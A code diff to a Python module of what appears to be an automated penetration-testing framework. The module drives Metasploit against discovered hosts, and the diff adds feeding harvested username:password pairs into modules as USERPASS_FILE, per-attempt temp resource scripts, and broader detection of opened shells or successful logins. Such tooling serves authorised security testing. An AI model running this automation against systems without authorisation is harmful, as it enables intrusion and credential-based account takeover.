@@ -3,8 +3,10 @@
 This phase uses the KnowledgeBase and CredentialStore to automate Metasploit exploitation.
 It maps services/CVEs discovered in earlier phases to known Metasploit modules.
 """
+import os
 import subprocess
 import logging
+import tempfile
 from core.config import FrameworkConfig
 from core.knowledge_base import Finding, ExploitLog
 from core.credential_store import CredentialStore
@@ -89,6 +91,19 @@ class metasploit_integration:
         except subprocess.CalledProcessError:
             return {"success": False, "error": "msfconsole not found in PATH."}
 
+        # Per-attempt temp dir — parallel module runs must not share a
+        # USERPASS_FILE or resource script, or they corrupt each other.
+        temp_dir = tempfile.mkdtemp(prefix="msf_")
+
+        # Write credentials to temporary file if available
+        creds_file_cmd = ""
+        if creds_list and len(creds_list) > 0:
+            creds_file = os.path.join(temp_dir, "msf_creds.txt")
+            with open(creds_file, "w") as f:
+                for user, passwd in creds_list:
+                    f.write(f"{user}:{passwd}\n")
+            log.info(f"Wrote {len(creds_list)} credentials to {creds_file}")
+            creds_file_cmd = f"set USERPASS_FILE {creds_file}"
         rhost_cmd = f"setg RHOSTS {rhost}"
         rport_cmd = f"setg RPORT {rport}" if rport else ""
         
@@ -103,13 +118,15 @@ use {module_name}
 {rport_cmd}
 {lhost_cmd}
 {lport_cmd}
+{creds_file_cmd}
+set VERBOSE true
 exploit -j -z 
 sessions -l
 exit -y
 """
         
-        # Write resource file
-        res_path = "/tmp/.msf_res_script.rc"
+        # Write resource file (unique per attempt)
+        res_path = os.path.join(temp_dir, "msf_res_script.rc")
         with open(res_path, "w") as f:
             f.write(resource_script)
 
@@ -125,16 +142,18 @@ exit -y
             )
             
             output = proc.stdout + proc.stderr
-            session_active = "Meterpreter" in output or "Shell" in output
+            session_active = ("Meterpreter" in output or "Shell" in output or "Authenticated" in output or "[+] Success:" in output)
+            has_error = "error" in output.lower() or "failed" in output.lower()
             
             return {
-                "success": session_active,
-                "output": output[:2000] # Truncate massive msfconsole output
+                "success": session_active and not has_error,
+                "output": output[:3000], # Truncate massive msfconsole output
+                "credentials_used": len(creds_list) if creds_list else 0
             }
         except subprocess.TimeoutExpired:
-            return {"success": False, "error": "Metasploit execution timed out."}
+            return {"success": False, "error": "Metasploit execution timed out.", "credentials_used": len(creds_list) if creds_list else 0}
         except Exception as e:
-            return {"success": False, "error": str(e)}
+            return {"success": False, "error": str(e), "credentials_used": len(creds_list) if creds_list else 0}
 
     def build_task_list(self) -> list[dict]:
         """Build Metasploit tasks from the engine-provided snapshot.
